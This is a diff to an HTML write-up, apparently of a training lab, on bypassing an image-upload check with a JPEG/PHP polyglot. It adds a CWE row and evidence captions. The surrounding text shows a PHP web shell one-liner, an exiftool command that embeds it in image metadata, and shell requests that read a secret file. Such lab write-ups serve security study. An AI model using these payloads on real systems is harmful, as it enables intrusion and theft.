@@ -297,6 +297,10 @@
 <td style="text-align: left;">Unrestricted File Upload / Remote Code Execution (RCE)</td>
 </tr>
 <tr>
+<td style="text-align: left;"><strong>CWE</strong></td>
+<td style="text-align: left;">CWE-434 (Unrestricted Upload of File with Dangerous Type)</td>
+</tr>
+<tr>
 <td style="text-align: left;"><strong>Difficulty</strong></td>
 <td style="text-align: left;">Practitioner</td>
 </tr>
@@ -314,7 +318,7 @@
 </tr>
 </tbody>
 </table>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261218133613.png" /></p>
+<p><img alt="Evidence 1 — Lab 15: RCE via Polyglot Web Shell Upload" src="../images/Pasted%20image%2020261218133613.png" /></p>
 <h3 id="attack-chain-summary">Attack Chain Summary</h3>
 <ol>
 <li><strong>Upload Validation Probing</strong>: Uploaded a plain PHP web shell (<code>&lt;?php system($_GET['cmd']); ?&gt;</code>), which was rejected as an invalid image. Tested <code>.php.jpg</code> extension bypass and Burp Intruder file-type fuzzing without success.</li>
@@ -335,29 +339,29 @@
 <h2 id="3-exploitation-walkthrough">3. Exploitation Walkthrough</h2>
 <h3 id="31-probing-avatar-upload-restrictions">3.1 Probing Avatar Upload Restrictions</h3>
 <p>Upon accessing the target web server and authenticating, we identified an <strong>Avatar</strong> upload feature on the account page.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222000956.png" /></p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222001032.png" /></p>
+<p><img alt="Evidence 2 — Lab 15: RCE via Polyglot Web Shell Upload" src="../images/Pasted%20image%2020261222000956.png" /></p>
+<p><img alt="Evidence 3 — Lab 15: RCE via Polyglot Web Shell Upload" src="../images/Pasted%20image%2020261222001032.png" /></p>
 <p>Uploading a raw PHP file containing <code>&lt;?php system($_GET['cmd']); ?&gt;</code> failed validation because the server checks for valid image content.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222001139.png" /></p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222001157.png" /></p>
+<p><img alt="Evidence 4 — Lab 15: RCE via Polyglot Web Shell Upload" src="../images/Pasted%20image%2020261222001139.png" /></p>
+<p><img alt="Evidence 5 — Lab 15: RCE via Polyglot Web Shell Upload" src="../images/Pasted%20image%2020261222001157.png" /></p>
 <p>We also tested double-extension bypasses (<code>php.jpg</code>) and Burp Intruder file-type fuzzing, confirming the server strictly validated image file structure.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222001321.png" /></p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222001545.png" /></p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222002848.png" /></p>
+<p><img alt="Evidence 6 — Lab 15: RCE via Polyglot Web Shell Upload" src="../images/Pasted%20image%2020261222001321.png" /></p>
+<p><img alt="Evidence 7 — Lab 15: RCE via Polyglot Web Shell Upload" src="../images/Pasted%20image%2020261222001545.png" /></p>
+<p><img alt="Evidence 8 — Lab 15: RCE via Polyglot Web Shell Upload" src="../images/Pasted%20image%2020261222002848.png" /></p>
 <h3 id="32-building-a-jpegphp-polyglot-with-exiftool">3.2 Building a JPEG/PHP Polyglot with <code>exiftool</code></h3>
 <p>Using a valid downloaded JPEG (<code>image.jpg</code>), we injected our PHP web shell into the JPEG <code>Comment</code> metadata field and saved it as <code>shell.php</code>:</p>
 <pre><code class="language-bash">exiftool -Comment=&quot;&lt;?php echo system(\$_GET['cmd']); ?&gt;&quot; image.jpg -o shell.php
 </code></pre>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222004847.png" /></p>
+<p><img alt="Evidence 9 — Lab 15: RCE via Polyglot Web Shell Upload" src="../images/Pasted%20image%2020261222004847.png" /></p>
 <p>Uploading <code>shell.php</code> bypassed the image content check and succeeded.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222004319.png" /></p>
+<p><img alt="Evidence 10 — Lab 15: RCE via Polyglot Web Shell Upload" src="../images/Pasted%20image%2020261222004319.png" /></p>
 <h3 id="33-executing-os-commands-amp-exfiltrating-the-secret">3.3 Executing OS Commands &amp; Exfiltrating the Secret</h3>
 <p>Requesting <code>/files/avatars/shell.php?cmd=whoami</code> executed our embedded PHP payload alongside the binary JPEG data, returning <code>carlos</code>.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222004405.png" /></p>
+<p><img alt="Evidence 11 — Lab 15: RCE via Polyglot Web Shell Upload" src="../images/Pasted%20image%2020261222004405.png" /></p>
 <p>We then read the target secret file via <code>/files/avatars/shell.php?cmd=cat+/home/carlos/secret</code>:</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222004508.png" /></p>
+<p><img alt="Evidence 12 — Lab 15: RCE via Polyglot Web Shell Upload" src="../images/Pasted%20image%2020261222004508.png" /></p>
 <p>Extracting <code>/home/carlos/secret</code> (<code>uF09B5oqnJ8rCTmiEoDAFkL3wQ3aPe6l</code>) confirmed full remote code execution on the target host.</p>
-<p><img alt="screenshot" src="../images/Pasted%20image%2020261222004820.png" /></p>
+<p><img alt="Evidence 13 — Lab 15: RCE via Polyglot Web Shell Upload" src="../images/Pasted%20image%2020261222004820.png" /></p>
 <hr />
 <h2 id="4-business-impact-amp-risk-assessment">4. Business Impact &amp; Risk Assessment</h2>
 <ul>
